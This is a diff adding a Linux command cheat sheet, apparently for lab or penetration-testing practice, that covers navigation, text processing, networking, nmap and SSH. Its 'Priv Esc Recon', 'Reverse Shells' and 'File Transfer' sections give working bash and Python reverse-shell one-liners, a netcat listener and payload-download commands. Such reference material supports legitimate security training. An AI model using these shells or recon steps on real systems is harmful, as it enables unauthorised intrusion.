@@ -1,0 +1,142 @@
+════════════════════════════════════════════════════════
+ 🐧 LINUX MASTER LAB — QUICK CHEAT SHEET
+════════════════════════════════════════════════════════
+
+── NAVIGATION ──────────────────────────────────────────
+pwd                    Print current directory
+ls -lahtr              List all files, human sizes, by time
+cd /path               Change directory
+cd -                   Go back to previous directory
+tree -La 2             Visual tree, 2 levels, show hidden
+file /path/to/file     Identify file type
+stat file              Full metadata of a file
+
+── FILE OPERATIONS ──────────────────────────────────────
+cat file               Print file
+head -20 file          First 20 lines
+tail -f file           Follow file live
+wc -l file             Count lines
+cp -r src dst          Copy recursively
+mv old new             Move/rename
+rm -rf dir             Delete directory
+xxd binary | head      Hex dump
+strings binary         Extract strings
+shred -uzn 3 file      Secure delete
+
+── PERMISSIONS ──────────────────────────────────────────
+chmod 755 file         rwxr-xr-x
+chmod 644 file         rw-r--r--
+chmod 600 file         rw-------
+chown user:group file  Change owner
+find / -perm -4000     Find SUID files
+find / -writable       Find writable files
+
+── TEXT PROCESSING ──────────────────────────────────────
+grep -ri "word" /dir   Case-insensitive recursive search
+grep -Eo 'regex' file  Extract matches only
+awk '{print $2}' file  Print 2nd column
+awk -F: '{print $1}'   Use : as delimiter
+sed 's/old/new/g'      Replace all occurrences
+cut -d: -f1 /etc/passwd  First field, colon-delimited
+sort -u file           Sort and deduplicate
+sort | uniq -c         Count occurrences
+awk '{sum+=$1}END{print sum}'  Sum column
+
+── PROCESSES ────────────────────────────────────────────
+ps auxf                All processes, tree format
+kill -9 PID            Force kill
+pgrep name             Find PID by name
+lsof -i :80            What's using port 80
+strace -p PID          Trace system calls
+watch -n 1 'cmd'       Repeat command every second
+
+── NETWORKING ───────────────────────────────────────────
+ip a                   Show interfaces
+ip r                   Show routes
+ss -tnlp               Listening TCP ports
+dig domain ANY         DNS all records
+dig +short -x IP       Reverse DNS
+ping -c 4 host         Ping 4 times
+nc -lvnp 4444          Listen on port 4444
+curl -v https://url    Verbose HTTP request
+
+── NMAP ─────────────────────────────────────────────────
+nmap -sn 192.168.1.0/24          Host discovery
+nmap -sV -sC -p- -T4 target      Full scan
+nmap -sU --top-ports 100 target  UDP scan
+nmap --script vuln target         Vuln scan
+nmap -O target                    OS detection
+
+── SSH ──────────────────────────────────────────────────
+ssh user@host                     Connect
+ssh -i key.pem user@host          Use key
+ssh -L 8080:127.0.0.1:80 user@h  Local tunnel
+ssh -D 1080 -N user@host          SOCKS proxy
+scp file user@host:/path          Copy file
+rsync -avz src/ user@host:/dst/  Sync directory
+
+── CRYPTO / HASHING ─────────────────────────────────────
+md5sum file                       MD5 hash
+sha256sum file                    SHA256 hash
+echo -n 'text' | md5sum           Hash a string
+echo 'text' | base64              Encode
+echo 'dGV4dA==' | base64 -d      Decode
+echo -n 'text' | xxd -p          Hex encode
+openssl rand -base64 32           Random password
+echo 'Hello' | tr 'A-Za-z' 'N-ZA-Mn-za-m'  ROT13
+
+── PRIV ESC RECON ───────────────────────────────────────
+id && whoami                      Who am I
+sudo -l                           What sudo can I run
+uname -r                          Kernel version
+find / -perm -4000 2>/dev/null    SUID binaries
+getcap -r / 2>/dev/null           Capabilities
+cat /etc/crontab                  Cron jobs
+cat /etc/passwd | cut -d: -f1     All users
+ss -tnlp | grep 127               Local-only services
+
+── REVERSE SHELLS ───────────────────────────────────────
+# Bash
+bash -i >& /dev/tcp/IP/PORT 0>&1
+
+# Python3
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("IP",PORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+
+# Upgrade shell
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+# Ctrl+Z → stty raw -echo → fg → export TERM=xterm
+
+── FILE TRANSFER ────────────────────────────────────────
+# Serve files
+python3 -m http.server 8080
+
+# Download
+wget http://IP:8080/file -O /tmp/file
+curl http://IP:8080/file -o /tmp/file
+
+# Base64 transfer
+base64 -w0 file.sh               # on source
+base64 -d <<< "BASE64" > file.sh # on target
+
+── QUICK ONE-LINERS ─────────────────────────────────────
+# Count failed SSH logins
+grep "Failed password" /var/log/auth.log | awk '{print $11}' | sort | uniq -c | sort -rn
+
+# Find files modified in last 24h
+find / -mtime -1 -type f 2>/dev/null
+
+# Extract IPs from file
+grep -Eo '([0-9]{1,3}\.){3}[0-9]{1,3}' file
+
+# Kill all processes by name
+pkill -9 -f "process_name"
+
+# Check if port is open
+nc -zv host port 2>&1
+
+# Disk usage top 10
+du -sh /* 2>/dev/null | sort -rh | head -10
+
+════════════════════════════════════════════════════════
+ Reference: mastering-linux-mastery.md
+════════════════════════════════════════════════════════
